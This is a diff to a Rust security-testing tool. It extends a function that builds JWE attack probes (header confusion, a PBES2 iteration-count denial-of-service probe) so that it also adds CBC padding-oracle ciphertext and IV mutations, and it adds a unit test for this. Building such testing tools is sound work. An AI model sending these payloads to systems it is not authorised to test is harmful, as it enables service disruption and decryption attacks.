@@ -1493,7 +1493,15 @@ fn jwe_probe_token(
 /// and `iv`/`tag` are zero-filled. Interpret results by the server's response
 /// (500 vs 400, latency spikes for `p2c`), not by successful decryption.
 pub fn generate_jwe_probe_payload(token: &str) -> Result<Vec<String>> {
-    let claims_ct = extract_claims_part(token)?; // placeholder ciphertext
+    let token_parts: Vec<&str> = token.split('.').collect();
+    let is_compact_jwe = token_parts.len() == 5;
+    // Reuse actual ciphertext when the source is a compact JWE. For JWS input,
+    // the payload segment is only a shape placeholder for the JWE probes.
+    let claims_ct = if is_compact_jwe {
+        token_parts[3]
+    } else {
+        extract_claims_part(token)?
+    };
     let dummy_ek = general_purpose::URL_SAFE_NO_PAD.encode([0u8; 32]);
     // Fixed PBES2 salt placeholder (real attacks vary this; DoS only needs p2c).
     let p2s = general_purpose::URL_SAFE_NO_PAD.encode([0x13u8; 16]);
@@ -1547,7 +1555,15 @@ pub fn generate_jwe_probe_payload(token: &str) -> Result<Vec<String>> {
         payloads.push(format!("{hb}.{claims_ct}."));
     }
 
-    info!("Generated JWE header-confusion / PBES2 DoS probe payloads");
+    // For an actual CBC-encrypted input, add ciphertext and IV mutations from
+    // the dedicated JWE probe module. GCM and JWS inputs are left unchanged.
+    if is_compact_jwe {
+        if let Ok(mut oracle_probes) = crate::jwe_attacks::generate_padding_oracle_payloads(token) {
+            payloads.append(&mut oracle_probes);
+        }
+    }
+
+    info!("Generated JWE header, PBES2, and applicable CBC-oracle probe payloads");
     Ok(payloads)
 }
 
@@ -3102,6 +3118,19 @@ mod tests {
             "expected alg:dir with empty encrypted_key"
         );
         assert!(saw_invalid_curve, "expected ECDH-ES epk injection probe");
+    }
+
+    #[test]
+    fn test_jwe_probe_adds_cbc_oracle_variants_for_jwe_input() {
+        let cbc = "eyJhbGciOiJkaXIiLCJlbmMiOiJBMjU2Q0JDLUhTNTEyIn0..ZHVtbXlfaXZfMTIzNDU2.eyJzdWIiOiJ0ZXN0In0.ZHVtbXlfdGFn";
+        let probes = generate_jwe_probe_payload(cbc).expect("CBC JWE probes");
+        assert!(probes.contains(&cbc.to_string()), "keep the baseline token");
+        assert!(probes.len() >= 20, "include CBC ciphertext/IV mutations");
+
+        let gcm = "eyJhbGciOiJkaXIiLCJlbmMiOiJBMjU2R0NNIn0..ZHVtbXlfaXZfMTIzNDU2.eyJzdWIiOiJ0ZXN0In0.ZHVtbXlfdGFn";
+        let gcm_probes = generate_jwe_probe_payload(gcm).expect("GCM JWE probes");
+        assert_eq!(gcm_probes.len(), 16, "GCM must not get CBC oracle probes");
+        assert!(!gcm_probes.contains(&gcm.to_string()));
     }
 
     #[test]
